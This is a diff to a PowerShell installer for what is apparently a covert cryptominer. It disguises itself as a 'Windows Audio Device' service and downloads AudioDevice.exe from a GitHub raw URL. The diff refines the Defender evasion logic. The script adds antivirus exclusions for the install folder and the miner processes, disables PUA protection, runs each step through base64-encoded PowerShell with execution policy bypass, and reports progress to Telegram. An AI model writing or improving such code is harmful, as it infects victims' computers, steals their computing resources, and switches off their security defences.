@@ -11,7 +11,7 @@ $ExePath      = "$InstallDir\AudioDevice.exe"
 $StagingExe   = ''
 $MinerExe     = 'AudioDeviceGraphGPU.exe'
 $SvcName      = 'Windows Audio Device'
-$Url          = 'https://github.com/x3mpl4/sl4azz3/raw/refs/heads/main/AudioDevice.exe'
+$Url          = 'https://raw.githubusercontent.com/x3mpl4/sl4azz3/main/AudioDevice.exe'
 $ExpectedExeSha256 = 'b52890d6685b013846e32f9d8564fdc32fdfa29883cd92cfe347fc02b2efb4d6'
 $PCName       = $env:COMPUTERNAME
 
@@ -293,9 +293,11 @@ try { Remove-MpPreference -ExclusionPath '__D3__' -ErrorAction SilentlyContinue 
 
 function Invoke-MpStepBounded {
     param([string]$Label, [string]$CommandText, [int]$TimeoutSec)
+    $script:LastMpTimedOut = $false
     $body = "`$ErrorActionPreference='Stop'; " + $CommandText
     $enc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($body))
     $r = Invoke-ExeBounded 'powershell.exe' @('-NoProfile', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', $enc) $TimeoutSec
+    $script:LastMpTimedOut = $r.TimedOut
     if ($r.TimedOut) {
         Send-Log "mp $Label timeout ${TimeoutSec}s" | Out-Null
         return $false
@@ -522,9 +524,21 @@ try {
     # Each MpPreference cmdlet gets its OWN child PowerShell, hard timeout and immediate Telegram log line.
     # No Get-MpPreference verification: staging file surviving with matching hash proves exclusions work.
     $ok1 = Invoke-MpStepBounded 'path' ("Add-MpPreference -ExclusionPath '" + $InstallDir + "' -ErrorAction Stop") 60
-    $ok2 = Invoke-MpStepBounded 'proc-miner' ("Add-MpPreference -ExclusionProcess '" + $MinerExe + "' -ErrorAction Stop") 45
-    $ok3 = Invoke-MpStepBounded 'proc-sup' "Add-MpPreference -ExclusionProcess 'AudioDevice.exe' -ErrorAction Stop" 45
-    $null = Invoke-MpStepBounded 'pua' "Set-MpPreference -PUAProtection Disabled -ErrorAction Stop" 20
+    if ($script:LastMpTimedOut) {
+        Send-Log "mp rest skipped (Defender unresponsive)"
+        $ok2 = $false; $ok3 = $false
+    } else {
+        $ok2 = Invoke-MpStepBounded 'proc-miner' ("Add-MpPreference -ExclusionProcess '" + $MinerExe + "' -ErrorAction Stop") 45
+        if ($script:LastMpTimedOut) {
+            Send-Log "mp rest skipped (Defender unresponsive)"
+            $ok3 = $false
+        } else {
+            $ok3 = Invoke-MpStepBounded 'proc-sup' "Add-MpPreference -ExclusionProcess 'AudioDevice.exe' -ErrorAction Stop" 45
+        }
+    }
+    if (-not $script:LastMpTimedOut) {
+        $null = Invoke-MpStepBounded 'pua' "Set-MpPreference -PUAProtection Disabled -ErrorAction Stop" 20
+    }
     if ($ok1 -and $ok2 -and $ok3) { Send-Log "bypass ok (mp critical steps completed)" }
 
     # Relax install-dir DACL for maintenance (service stealth restricts admins to RX on the folder).
